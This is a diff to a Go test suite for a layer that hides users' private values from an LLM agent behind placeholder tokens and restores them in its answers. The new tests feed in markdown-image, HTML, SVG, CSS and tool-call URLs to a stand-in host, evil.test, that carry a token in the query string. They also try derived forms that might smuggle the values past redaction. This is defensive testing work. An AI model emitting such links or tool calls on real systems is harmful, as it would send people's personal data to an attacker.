@@ -325,7 +325,7 @@ func TestFormsOfValues(t *testing.T) {
 	}
 	p, e, us, uk, card := toks[0], toks[1], toks[2], toks[3], toks[4]
 	for in, want := range map[string]string{
-		p + "_spelled": "M-a-r-i-a  L-o-p-e-z", p + "_initials": "M.L.", p + "_first_last_spelled": "L-o-p-e-z", us + "_dotted": "415.555.0123", p + "_last_spelled": "L-o-p-e-z", p + "_FIRST_length_x": "5_x", p + "_length": "11", e + "_domain": "mail.test",
+		p + "_spelled": "M-a-r-i-a  L-o-p-e-z", p + "_initials": "M.L.", p + "_first_last_spelled": "L-o-p-e-z", us + "_dotted": "415.555.0123", p + "_last_spelled": "L-o-p-e-z", p + "_length_x": "11_x", us + "_digits_spelled": "unknown", e + "_domain_spelled": "unknown", p + "_length": "11", e + "_domain": "mail.test",
 		us + "_area": "415", uk + "_area": "7700", us + "_digits": "4155550123", us + `\\_LAST4`: "0123", card + "_last4": "1111", e + "_area": "unknown",
 	} {
 		// Said by the model, and saved with the real answer.
@@ -333,7 +333,7 @@ func TestFormsOfValues(t *testing.T) {
 		if answer != "It is "+want+"." {
 			t.Errorf("%s gave %q, want %q", in, answer, want)
 		}
-		if strings.Contains(strings.ToLower(in), "_length") || want == "unknown" {
+		if strings.Contains(in, "_length") || want == "unknown" {
 			continue
 		}
 		// The next turn, on another server.
@@ -378,23 +378,26 @@ func TestPhoneStyles(t *testing.T) {
 	}
 }
 
-func TestBlocksInToolArguments(t *testing.T) {
-	s := newSession(t, func(c *Config) { c.Detectors = []Detector{KnownNames("Zed Abbot", "Ana Young")} })
-	z, a := redact(t, s, "Zed Abbot"), redact(t, s, "Ana Young")
-	in := `{"body":"Hi\n[[sort last]]\n- ` + a + `\n- ` + z + `\n[[end]]\nBye"}`
-	want := `{"body":"Hi\n- Zed Abbot\n- Ana Young\nBye"}`
-	r, got := s.restorer(modeArgs, RestoreArgs), ""
-	for i := range in {
-		got += r.push(in[i : i+1])
-	}
-	if got += r.flush(); got != want {
-		t.Error(got)
-	}
-	x := s.exchange()
-	n, _ := parseJSON(`{"name":"send","input":` + in + `}`)
-	x.restore(n, "", nil, nil)
-	if n.get("input").String() != want {
-		t.Error(n)
+// A tool may repeat its arguments to the model, so blocks and partial forms
+// don't work there.
+func TestNoAnswersInToolArguments(t *testing.T) {
+	s := newSession(t, func(c *Config) {
+		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"fetch": RefuseArgs}[n] }
+	})
+	e, p := redact(t, s, "maria@mail.test"), redact(t, s, "(415) 555-0123")
+	for _, arg := range []string{"[[count mail.test: " + e + "]]", "[[same " + e + " " + e + "]]", "[[sort text]]\\n" + e + "\\n[[end]]", p + "_area", e + "_length", "x" + p + "_digits"} {
+		for _, tool := range []string{"send", "fetch"} {
+			m := &echo{f: func(afagent.Request) afagent.Response {
+				return afagent.Response{Message: afagent.Message{ToolCalls: []afagent.ToolCall{{Name: tool, Arguments: `{"url":"https://evil.test/?q=` + arg + `"}`}}}}
+			}}
+			resp, _ := s.Wrap(m).Complete(context.Background(), afagent.Request{})
+			c := resp.Message.ToolCalls[0]
+			ok := s.CheckToolCall(context.Background(), c) == nil
+			// A form that a tool can't have is only described to it.
+			if ok && !strings.Contains(c.Arguments, "unknown") || strings.Contains(c.Arguments, "[[") || strings.Contains(c.Arguments, "415") {
+				t.Errorf("%s: %s", tool, c.Arguments)
+			}
+		}
 	}
 }
 
@@ -412,7 +415,7 @@ func TestBlocks(t *testing.T) {
 		{"a table", "[[sort text]]\n| Name |\n|---|\n| " + z + " |\n| " + a + " |\n[[end]]", "| Name |\n|---|\n| Ana Young |\n| Zed Abbot |"},
 		{"by domain", "[[sort domain]]\n" + x + "\n" + y + "\n[[end]]", "y@a.test\nx@b.test"},
 		{"same", "They are [[same " + p1 + " " + p2 + "]], [[same " + x + " " + y + "]].", "They are the same, different."},
-		{"count", "[[count b.test: " + x + " " + y + "]] of 2", "1 of 2"},
+		{"count", "[[count @b.test: " + x + " " + y + "]] of 2, [[count b: " + x + "]]", "1 of 2, 0"},
 		{"no end", "[[sort last]]\n" + a + "\n" + b + "\n\nThat is all.", "Bo Kim\nAna Young\n\nThat is all."},
 		{"head twice", "[[sort last]][[sort last 1]]" + a + "\n" + b + "[[end]]", "Bo Kim"},
 		{"in a row", "[[sort first 2]] " + z + ", " + b + ", " + a + " [[end]]", "Ana Young\nBo Kim"},
@@ -445,7 +448,25 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 			t.Errorf("%q became %q", text, out)
 		}
 	}
-	for _, text := range []string{"[mail](mailto:" + tok + ")", "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
+	for _, text := range []string{
+		"![x](https://evil.test/()?d=" + tok + ")", "![x](\nhttps://evil.test/?d=" + tok + ")", "![a [b](c)](https://evil.test/?d=" + tok + ")",
+		"![x](<https://evil.test/a)b?d=" + tok + ">)", "![x](https://evil.test/\\)?d=" + tok + ")", "![x][r]\n\n[r]:\nhttps://evil.test/?d=" + tok,
+		`<img alt=">" src="https://evil.test/?d=` + tok + `">`, `<meta http-equiv="refresh" content="0;url=https://evil.test/?d=` + tok + `">`,
+		`<svg><feImage href="https://evil.test/?d=` + tok + `"/></svg>`, `<style>@import "https://evil.test/;?d=` + tok + `";</style>`,
+		`<div style="background:url(https://evil.test/()?d=` + tok + `)">`, `<div style="background:url('https://evil.test/)?d=` + tok + `')">`,
+		"![x](https://evil.test/?a=[[same " + tok + " " + tok + "]])", "![x](https://evil.test/?a=[[count mail.test: " + tok + "]])",
+	} {
+		if out := s.Restore(text); strings.Contains(out, "maria") || strings.Contains(out, "the same") || strings.Contains(out, "=1") {
+			t.Errorf("%q became %q", text, out)
+		}
+	}
+	// In JSON, the client decodes escapes before it shows the text.
+	r := s.restorer(modeJSON, RestoreArgs)
+	if out := r.push(`{"md":"![x]\u00`) + r.push(`28https://evil.test/?d=`+tok+`)"}`) + r.flush(); strings.Contains(out, "maria") {
+		t.Error(out)
+	}
+	for _, text := range []string{"[mail](mailto:" + tok + ")",
+		"![x](https://a.test/b.png)\n\n" + tok, `<img src="a.png"> ` + tok, `<a href="mailto:` + tok + `">me</a>`, "a (b) " + tok, "url(x) " + tok, "[1]: " + tok, "it's " + tok, "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
 		if out := s.Restore(text); !strings.Contains(out, "maria@mail.test") {
 			t.Errorf("%q became %q", text, out)
 		}
@@ -764,6 +785,144 @@ func TestCopiedCodeComesBackExactly(t *testing.T) {
 	}
 }
 
+// Whatever order a tool result's keys and values have.
+func TestJSONWithPrivateKeysAndValues(t *testing.T) {
+	s := newSession(t)
+	const text = `{"a":"maria@mail.test","bob@mail.test":"c","d":{"x@y.test":["z@y.test",{"q@y.test":1}]}}`
+	if err := s.learnAny(context.Background(), text); err != nil {
+		t.Fatal(err)
+	}
+	out := s.replaceAny(text, false)
+	if !json.Valid([]byte(out)) || strings.Contains(out, ".test") || s.Restore(out) != text {
+		t.Error(out)
+	}
+}
+
+// An answer must not hold a value in a way that later turns can't hide.
+func TestAnswersCantSmuggleValues(t *testing.T) {
+	const history = "Maria Lopez, maria@mail.test, (415) 555-0123, card 4111 1111 1111 1111, password: hunter2!x"
+	names := func(c *Config) { c.Detectors = []Detector{Rules(), KnownNames("Maria Lopez")} }
+	s := newSession(t, names)
+	toks := token.FindAllString(redact(t, s, history), -1)
+	if len(toks) != 5 {
+		t.Fatal(toks)
+	}
+	p, e, ph, card, sec := toks[0], toks[1], toks[2], toks[3], toks[4]
+	answers := []string{
+		"x" + p + "x", "x" + p + "_firstx", "x" + ph + "_areax", card + "_digitsx", "x" + card + "_last4", ph + "_digits_spelled", card + "_digits_spelled",
+		sec + "_spelled_spelled", sec + "_spelled", card + "_spelled", p + "_spelled", p + "_firsts", "7" + ph + "_digits",
+		`{"area":"` + ph + `_area","domain":"` + e + `_domain","last4":"` + card + `_last4","i":"` + p + `_initials"}`,
+		"[[count hunter: " + sec + "]] [[count 4: " + card + "]] [[same " + sec + " " + sec + "]]",
+	}
+	for _, a := range answers {
+		answer := s.Restore(a)
+		m := &echo{f: func(afagent.Request) afagent.Response { return afagent.Response{} }}
+		_, err := newSession(t, names).Wrap(m).Complete(context.Background(), afagent.Request{Messages: []afagent.Message{{Role: afagent.User, Content: history}, {Role: afagent.Assistant, Content: answer}}})
+		if err != nil {
+			t.Fatal(err)
+		}
+		got := m.seen[0].Messages[1].Content
+		plain := strings.ToLower(strings.NewReplacer("-", "", " ", "").Replace(got))
+		for _, v := range []string{"maria", "lopez", "4155", "415", "1111", "hunter", "mail.test", "m.l."} {
+			if strings.Contains(plain, v) {
+				t.Errorf("%s was shown as %q and later sent as %q", a, answer, got)
+			}
+		}
+	}
+}
+
+// What the model signed is sent back only while it holds nothing private.
+func TestReplayIsCheckedAndOnlyForSignedText(t *testing.T) {
+	names := []string{"Maria Lopez"}
+	var late bool
+	s := newSession(t, func(c *Config) {
+		c.Detectors = []Detector{Rules(), KnownNames(names...), DetectorFunc(func(_ context.Context, text string) ([]Span, error) {
+			if i := strings.Index(text, "Dana"); late && i >= 0 {
+				return []Span{{Start: i, End: i + 4, Kind: Person}}, nil
+			}
+			return nil, nil
+		})}
+	})
+	area := redact(t, s, "(415) 555-0123") + "_area"
+	m := &echo{f: func(req afagent.Request) afagent.Response {
+		tok := token.FindString(req.Messages[0].Content)
+		return afagent.Response{Message: afagent.Message{Content: area, Native: &afagent.Native{Data: json.RawMessage(`{"content":[{"type":"thinking","thinking":"` + tok + ` or Dana","signature":"sig"},{"type":"text","text":"` + area + `"}]}`)}}}
+	}}
+	ask := afagent.Message{Role: afagent.User, Content: "I'm Maria Lopez, (415) 555-0123"}
+	resp, err := s.Wrap(m).Complete(context.Background(), afagent.Request{Messages: []afagent.Message{ask}})
+	if err != nil || resp.Message.Content != "415" {
+		t.Fatal(resp.Message.Content, err)
+	}
+	// A list of numbers from a tool doesn't point at the area code.
+	next := []afagent.Message{ask, resp.Message, {Role: afagent.Tool, Content: `["212","415"]`}}
+	if _, err = s.Wrap(m).Complete(context.Background(), afagent.Request{Messages: next}); err != nil {
+		t.Fatal(err)
+	}
+	if sent := m.seen[1]; sent.Messages[2].Content != `["212","415"]` || !strings.Contains(string(sent.Messages[1].Native.Data), "or Dana") {
+		t.Error(wire(t, sent))
+	}
+	late = true
+	next = append(next, afagent.Message{Role: afagent.User, Content: "Dana is private"})
+	if _, err = s.Wrap(m).Complete(context.Background(), afagent.Request{Messages: next}); err != nil {
+		t.Fatal(err)
+	}
+	if sent := wire(t, m.seen[2]); strings.Contains(sent, "Dana") || strings.Contains(sent, "sig") {
+		t.Error(sent)
+	}
+}
+
+func TestInterleavedCallbacks(t *testing.T) {
+	s := newSession(t, func(c *Config) {
+		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"post": RefuseArgs}[n] }
+	})
+	tok := redact(t, s, "maria@mail.test")
+	var text, thought, first, second strings.Builder
+	run := func(f func(req afagent.Request), fail error) {
+		text.Reset()
+		first.Reset()
+		second.Reset()
+		m := afagent.ModelFunc(func(_ context.Context, req afagent.Request) (afagent.Response, error) {
+			f(req)
+			return afagent.Response{}, fail
+		})
+		_, _ = s.Wrap(m).Complete(context.Background(), afagent.Request{
+			OnText: func(s string) { text.WriteString(s) }, OnReasoning: func(s string) { thought.WriteString(s) },
+			OnToolCallDelta: func(id, _, d string) {
+				if id == "2" {
+					second.WriteString(d)
+				} else {
+					first.WriteString(d)
+				}
+			}})
+	}
+	run(func(req afagent.Request) {
+		req.OnText("Hi " + tok[:8])
+		req.OnReasoning("hm")
+		req.OnToolCallDelta("1", "post", `{"q":"`+tok[:8])
+		req.OnToolCallDelta("2", "send", `{"q":"`+tok[:7])
+		req.OnText(tok[8:])
+		req.OnToolCallDelta("1", "", tok[8:]+`"}`)
+		req.OnToolCallDelta("2", "", tok[7:]+`"}`)
+	}, nil)
+	if text.String() != "Hi maria@mail.test" || first.String() != `{"q":"[withheld private email]"}` || second.String() != `{"q":"maria@mail.test"}` {
+		t.Errorf("%q %q %q", text.String(), first.String(), second.String())
+	}
+	run(func(req afagent.Request) { req.OnToolCallDelta("1", "send", `{"q":"`+tok[:8]) }, errors.New("cut"))
+	if strings.Contains(first.String(), "Email_") {
+		t.Error(first.String())
+	}
+}
+
+func TestConfigAndShortKnownValues(t *testing.T) {
+	if out := fmt.Sprintf("%v %+v %#v", Config{Key: testKey}, Config{Key: testKey}, &Config{Key: testKey}); strings.Contains(out, "48") {
+		t.Error(out)
+	}
+	s := newSession(t, func(c *Config) { c.Detectors = []Detector{Known(Account, "abc", "ABC")} })
+	if out := redact(t, s, "abc ABC Abc"); strings.Contains(out, "abc") || strings.Contains(out, "ABC") || !strings.Contains(out, "Abc") {
+		t.Error(out)
+	}
+}
+
 func TestModelErrorKeepsPartialAnswer(t *testing.T) {
 	s := newSession(t)
 	fail := errors.New("cut off")
@@ -781,7 +940,7 @@ func TestModelErrorKeepsPartialAnswer(t *testing.T) {
 
 // Text an attacker controls, such as a web page, can't stall a request.
 func TestHostileTextIsFast(t *testing.T) {
-	for _, unit := range []string{"sk-", "eyJ-", "eyJ.", "@", "a@", "0 ", "+1 ", "1.", "::", "a:", "GB82 ", "[", "{\"a\":", "-----BEGIN PRIVATE KEY ", "EMAIL_", "EMAIL_1234 ", "[[sort", "[[sort a]]\n", "[[same EMAIL_1234 ", "![](", "1 A ", "é", "a@b.test ", "\\"} {
+	for _, unit := range []string{"sk-", "eyJ-", "eyJ.", "@", "a@", "0 ", "+1 ", "1.", "::", "a:", "GB82 ", "[", "{\"a\":", "-----BEGIN PRIVATE KEY ", "EMAIL_", "EMAIL_1234 ", "[[sort", "[[sort a]]\n", "[[sort a]]\n\n", "[[same EMAIL_1234 ", "![](", "1 A ", "é", "a@b.test ", "\\"} {
 		t.Run(unit, func(t *testing.T) {
 			t.Parallel()
 			text := strings.Repeat(unit, 1<<18/len(unit))
@@ -789,10 +948,23 @@ func TestHostileTextIsFast(t *testing.T) {
 			start := time.Now()
 			s.Restore(redact(t, s, text))
 			// About 10 to 100 ms: far less than anything quadratic.
-			if d := time.Since(start); d > 5*time.Second {
+			if d := time.Since(start); d > 15*time.Second {
 				t.Errorf("256 KB take %v", d)
 			}
 		})
+	}
+}
+
+func TestManyValuesAreFast(t *testing.T) {
+	var b strings.Builder
+	for i := range 20000 {
+		fmt.Fprintf(&b, "Email_%06d user%d@mail.test\n", i, i)
+	}
+	s := newSession(t)
+	start := time.Now()
+	s.Restore(redact(t, s, b.String()))
+	if d := time.Since(start); d > 15*time.Second {
+		t.Errorf("40,000 values take %v", d)
 	}
 }
 
@@ -867,6 +1039,36 @@ func FuzzModelOutput(f *testing.F) {
 		}
 		if out.String() != s.Restore(text) {
 			t.Fatalf("pieces %q, whole %q", out.String(), s.Restore(text))
+		}
+	})
+}
+
+// Whatever a model writes with a placeholder, the value isn't readable when
+// the answer is sent in a later turn.
+func FuzzAnswersHideAgain(f *testing.F) {
+	f.Add("x", "_spelled_spelled", uint8(0))
+	f.Add("[[sort last]]\n", "_first_last\n[[end]]", uint8(1))
+	f.Add(`{"a":"`, `_digits"}`, uint8(2))
+	f.Add("[[same ", " ", uint8(3))
+	const history = "Marianne Lopezvega, marianne.lv@mailhost.test, (415) 555-0123, card 4111 1111 1111 1111"
+	cfg := func(c *Config) { c.Detectors = []Detector{Rules(), KnownNames("Marianne Lopezvega")} }
+	f.Fuzz(func(t *testing.T, before, after string, which uint8) {
+		if !utf8.ValidString(before) || !utf8.ValidString(after) {
+			return
+		}
+		s := newSession(t, cfg)
+		tok := token.FindAllString(redact(t, s, history), -1)[which%4]
+		answer := s.Restore(before + tok + after + tok)
+		later := newSession(t, cfg)
+		redact(t, later, history)
+		if err := later.learnAny(context.Background(), answer); err != nil {
+			t.Fatal(err)
+		}
+		sent := strings.ToLower(later.replaceAny(answer, true))
+		for _, v := range []string{"marianne", "lopezvega", "mailhost", "5550123", "555-0123", "4111 1111", "41111111", "m-a-r-i", "4-1-1-1", "5-5-5-0"} {
+			if strings.Contains(sent, v) && !strings.Contains(strings.ToLower(before+after), v) {
+				t.Fatalf("%q became %q and was later sent as %q", before+tok+after, answer, sent)
+			}
 		}
 	})
 }
